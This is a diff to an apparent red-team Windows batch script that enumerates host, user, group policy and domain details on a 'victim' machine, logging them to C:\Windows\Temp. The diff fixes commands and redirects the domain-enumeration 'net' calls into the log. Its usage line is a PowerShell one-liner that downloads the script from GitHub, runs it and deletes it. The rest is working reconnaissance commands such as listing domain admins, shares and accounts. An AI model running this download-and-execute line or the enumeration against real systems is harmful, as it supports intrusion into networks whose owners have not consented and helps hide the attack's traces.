@@ -1,5 +1,5 @@
 rem Usage: powershell.exe "wget https://raw.githubusercontent.com/BankSecurity/Red_Team/master/Discovery/Host_Recon_Complete.bat -o C:\Windows\Temp\Host_Recon_Complete.bat;C:\Windows\Temp\Host_Recon_Complete.bat;del C:\Windows\Temp\Host_Recon_Complete.bat"
-rem Description: Windows enumeration scrip
+rem Description: Windows enumeration script
 
 rem --------------------------------- Host and user details ------------------------------------------
 
@@ -42,7 +42,7 @@ echo. >> C:\Windows\Temp\Host_Recon_Complete.txt
 
 echo 5.1. Display which group policies are applied and info about the OS if victim is the member of a domain: >> C:\Windows\Temp\Host_Recon_Complete.txt
 echo --------------------------- >> C:\Windows\Temp\Host_Recon_Complete.txt
-gpreport >> C:\Windows\Temp\Host_Recon_Complete.txt
+gpresult >> C:\Windows\Temp\Host_Recon_Complete.txt
 echo. >> C:\Windows\Temp\Host_Recon_Complete.txt
 echo. >> C:\Windows\Temp\Host_Recon_Complete.txt
 
@@ -97,15 +97,15 @@ echo. >> C:\Windows\Temp\Host_Recon_Complete.txt
 
 echo 9.3. enumerate the domain >> C:\Windows\Temp\Host_Recon_Complete.txt
 echo --------------------------- >> C:\Windows\Temp\Host_Recon_Complete.txt
-net localgroup users /domain
-net user Administrator /domain
-net localgroup administrators
-net use
-net share
-net group "domain admins" /domain
-net config workstation
-net accounts
-net view
+net localgroup users /domain >> C:\Windows\Temp\Host_Recon_Complete.txt
+net user Administrator /domain >> C:\Windows\Temp\Host_Recon_Complete.txt
+net localgroup administrators >> C:\Windows\Temp\Host_Recon_Complete.txt
+net use >> C:\Windows\Temp\Host_Recon_Complete.txt
+net share >> C:\Windows\Temp\Host_Recon_Complete.txt
+net group "domain admins" /domain >> C:\Windows\Temp\Host_Recon_Complete.txt
+net config workstation >> C:\Windows\Temp\Host_Recon_Complete.txt
+net accounts >> C:\Windows\Temp\Host_Recon_Complete.txt
+net view >> C:\Windows\Temp\Host_Recon_Complete.txt
 echo. >> C:\Windows\Temp\Host_Recon_Complete.txt
 echo. >> C:\Windows\Temp\Host_Recon_Complete.txt
 
